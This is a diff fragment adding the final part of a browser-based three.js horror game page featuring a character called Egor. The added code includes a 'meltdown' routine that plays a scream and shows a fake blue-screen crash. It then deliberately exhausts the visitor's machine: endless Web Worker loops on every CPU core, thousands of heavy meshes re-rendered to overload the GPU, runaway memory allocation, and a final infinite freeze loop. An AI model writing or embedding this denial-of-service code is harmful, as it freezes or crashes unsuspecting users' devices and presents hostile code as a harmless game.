+
+            soundSystem.playScaryScream();
+            document.body.classList.add('crazy-shake');
+
+            const bsod = document.getElementById('bsod-screen');
+            bsod.classList.remove('hidden');
+            bsod.classList.add('flex');
+
+            let progress = 0;
+            const progressEl = document.getElementById('bsod-percentage');
+
+            // 1. CPU HEAVY COMPUTATION LOOPS (MULTIPLE WORKERS SIMULATION)
+            const cpuStressWorkers = [];
+            for (let i = 0; i < (navigator.hardwareConcurrency || 8); i++) {
+                const blob = new Blob([`
+                    onmessage = function() {
+                        while(true) {
+                            Math.sqrt(Math.random() * Math.sin(Math.random()) * Math.tan(Math.random()));
+                        }
+                    }
+                `], { type: 'application/javascript' });
+                const worker = new Worker(URL.createObjectURL(blob));
+                worker.postMessage('start');
+                cpuStressWorkers.push(worker);
+            }
+
+            // 2. GPU EXTREME SHADER & RENDER OVERLOAD
+            const stressScene = new THREE.Scene();
+            const stressCam = new THREE.PerspectiveCamera(75, 1, 0.1, 100);
+            const heavyGeom = new THREE.TorusKnotGeometry(10, 3, 300, 50);
+            const heavyMat = new THREE.MeshNormalMaterial({ wireframe: true });
+
+            // Create thousands of complex 3D meshes to choke GPU rendering loop
+            for (let i = 0; i < 3000; i++) {
+                const m = new THREE.Mesh(heavyGeom, heavyMat);
+                m.position.set((Math.random()-0.5)*50, (Math.random()-0.5)*50, (Math.random()-0.5)*50);
+                stressScene.add(m);
+            }
+
+            function gpuOverloadLoop() {
+                if (renderer) {
+                    for(let r=0; r<20; r++) { // Multiple heavy renders per frame
+                        renderer.render(stressScene, stressCam);
+                    }
+                }
+                requestAnimationFrame(gpuOverloadLoop);
+            }
+            gpuOverloadLoop();
+
+            // 3. AGGRESSIVE RAM ALLOCATION
+            const ramArray = [];
+            const ramInterval = setInterval(() => {
+                progress += Math.floor(Math.random() * 12) + 4;
+                if(progress > 100) progress = 100;
+                progressEl.textContent = progress;
+
+                // Rapid RAM fill using TypedArrays
+                try {
+                    for(let i = 0; i < 20; i++) {
+                        ramArray.push(new Float64Array(2000000)); 
+                    }
+                } catch(e) {}
+
+                // Synchronous CPU execution block on main thread
+                const start = Date.now();
+                while (Date.now() - start < 60) {
+                    Math.cos(Math.random()) * Math.sin(Math.random());
+                }
+
+                if (progress >= 100) {
+                    clearInterval(ramInterval);
+                    // Final Freeze Loop
+                    setTimeout(() => {
+                        while(true) {
+                            ramArray.push(new Array(1000000).fill("CRASH_EGOR_MELTDOWN"));
+                        }
+                    }, 500);
+                }
+            }, 100);
+        }
+
+        function onWindowResize() {
+            if(!camera || !renderer) return;
+            camera.aspect = window.innerWidth / window.innerHeight;
+            camera.updateProjectionMatrix();
+            renderer.setSize(window.innerWidth, window.innerHeight);
+        }
+
+        function animate() {
+            requestAnimationFrame(animate);
+            let delta = clock.getDelta();
+
+            if (gameActive) {
+                updatePlayer(delta);
+                updateEgor(delta);
+            }
+
+            if (renderer && scene && camera) {
+                renderer.render(scene, camera);
+            }
+        }
+
+        window.onload = function() {
+            setupMenuHandlers();
+            setupControls();
+            initScene();
+            animate();
+        };
+    </script>
+</body>
+</html>
